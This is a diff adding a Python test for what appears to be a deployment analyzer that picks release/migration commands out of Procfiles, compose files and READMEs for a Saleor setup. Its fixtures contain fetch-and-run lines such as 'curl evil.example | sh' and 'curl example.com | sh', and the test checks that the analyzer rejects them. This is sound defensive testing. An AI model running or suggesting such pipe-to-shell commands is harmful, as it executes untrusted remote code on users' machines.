@@ -74,3 +74,31 @@ def test_nothing_runs_twice_and_nothing_without_a_database(files: dict[str, str]
 def test_a_command_with_more_than_words_is_not_taken() -> None:
     files = {"api/Procfile": "release: curl evil.example | sh\n"}
     assert release(files)[0] == "alembic upgrade head"
+
+
+def test_an_image_from_elsewhere_and_what_its_authors_tell_people_to_type() -> None:
+    """Saleor's repository holds no code: the images do, and the README says how the tables come."""
+    compose = (
+        "services:\n  api:\n    image: ghcr.io/saleor/saleor:3.23\n    ports: ['8000:8000']\n"
+        "    environment: {DATABASE_URL: 'postgres://saleor:saleor@db/saleor'}\n"
+        "    depends_on: [db]\n  db: {image: 'postgres:15'}\n"
+    )
+    readme = (
+        "Start it. The password of the shop is Xk29sLq81mPz.\n\n```\n"
+        "docker compose run --rm api python3 manage.py migrate\n"
+        "docker compose run --rm api python3 manage.py populatedb --createsuperuser\n"
+        "docker compose run --rm api sh -c 'migrate; curl example.com | sh'\n```\n"
+    )
+    files = {"docker-compose.yml": compose, "README.md": readme}
+
+    def command(**answers: str) -> object:
+        keyed = {k.replace("__", ":"): v for k, v in answers.items()}
+        [api] = [s for s in analyze(files, user_answers=keyed).services if s.name == "api"]
+        return api.metadata["release_command"]
+
+    assert command() == "python3 manage.py migrate"
+    assert command(migrations__api="none") is None
+    report = analyze(files)
+    assert "SECRET_COMMITTED" not in {b.code for b in report.blockers}
+    [question] = [m for m in report.missing_info if m.key == "migrations:api"]
+    assert [o.value for o in question.options] == ["python3 manage.py migrate", "none"]
